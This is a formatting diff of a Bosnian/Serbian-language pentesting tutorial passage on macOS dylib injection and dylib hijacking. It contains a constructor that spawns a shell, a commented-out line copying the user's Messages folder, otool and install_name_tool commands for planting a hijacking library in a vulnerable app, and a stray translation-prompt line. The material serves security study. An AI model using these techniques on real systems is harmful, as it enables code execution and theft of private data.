@@ -16,10 +16,10 @@ __attribute__((constructor))
 
 void myconstructor(int argc, const char **argv)
 {
-syslog(LOG_ERR, "[+] dylib injected in %s\n", argv[0]);
-printf("[+] dylib injected in %s\n", argv[0]);
-execv("/bin/bash", 0);
-//system("cp -r ~/Library/Messages/ /tmp/Messages/");
+    syslog(LOG_ERR, "[+] dylib injected in %s\n", argv[0]);
+    printf("[+] dylib injected in %s\n", argv[0]);
+    execv("/bin/bash", 0);
+    //system("cp -r ~/Library/Messages/ /tmp/Messages/");
 }
 ```
 Binary za napad:
@@ -29,8 +29,8 @@ Binary za napad:
 
 int main()
 {
-printf("Hello, World!\n");
-return 0;
+    printf("Hello, World!\n");
+    return 0;
 }
 ```
 Injekcija:
@@ -54,13 +54,13 @@ Ciljani ranjivi binary je `/Applications/VulnDyld.app/Contents/Resources/lib/bin
 ```bash
 # Check where are the @rpath locations
 otool -l "/Applications/VulnDyld.app/Contents/Resources/lib/binary" | grep LC_RPATH -A 2
-cmd LC_RPATH
-cmdsize 32
-path @loader_path/. (offset 12)
+          cmd LC_RPATH
+      cmdsize 32
+         path @loader_path/. (offset 12)
 --
-cmd LC_RPATH
-cmdsize 32
-path @loader_path/../lib2 (offset 12)
+          cmd LC_RPATH
+      cmdsize 32
+         path @loader_path/../lib2 (offset 12)
 ```
 {{#endtab}}
 
@@ -68,9 +68,9 @@ path @loader_path/../lib2 (offset 12)
 ```bash
 # Check libraries loaded using @rpath and the versions used
 otool -l "/Applications/VulnDyld.app/Contents/Resources/lib/binary" | grep "@rpath" -A 3
-name @rpath/lib.dylib (offset 24)
-time stamp 2 Thu Jan  1 01:00:02 1970
-current version 1.0.0
+         name @rpath/lib.dylib (offset 24)
+   time stamp 2 Thu Jan  1 01:00:02 1970
+      current version 1.0.0
 compatibility version 1.0.0
 # Check the versions
 ```
@@ -96,7 +96,7 @@ Dakle, moguće je izvršiti hijacking! Kreirajte library koja **izvršava proizv
 
 __attribute__((constructor))
 void custom(int argc, const char **argv) {
-NSLog(@"[+] dylib hijacked in %s", argv[0]);
+    NSLog(@"[+] dylib hijacked in %s", argv[0]);
 }
 ```
 Pošaljite sadržaj koji treba prevesti.
@@ -108,18 +108,18 @@ Putanja za reexport kreirana u biblioteci relativna je u odnosu na loader; prome
 ```bash
 #Check relative
 otool -l /tmp/lib.dylib| grep REEXPORT -A 2
-cmd LC_REEXPORT_DYLIB
-cmdsize 48
-name @rpath/libjli.dylib (offset 24)
+         cmd LC_REEXPORT_DYLIB
+         cmdsize 48
+         name @rpath/libjli.dylib (offset 24)
 
 #Change the location of the library absolute to absolute path
 install_name_tool -change @rpath/lib.dylib "/Applications/VulnDyld.app/Contents/Resources/lib2/lib.dylib" /tmp/lib.dylib
 
 # Check again
 otool -l /tmp/lib.dylib| grep REEXPORT -A 2
-cmd LC_REEXPORT_DYLIB
-cmdsize 128
-name /Applications/Burp Suite Professional.app/Contents/Resources/jre.bundle/Contents/Home/lib/libjli.dylib (offset 24)
+          cmd LC_REEXPORT_DYLIB
+      cmdsize 128
+         name /Applications/Burp Suite Professional.app/Contents/Resources/jre.bundle/Contents/Home/lib/libjli.dylib (offset 24)
 ```
 Na kraju je samo kopirajte na **kompromitovanu lokaciju**:
 ```bash
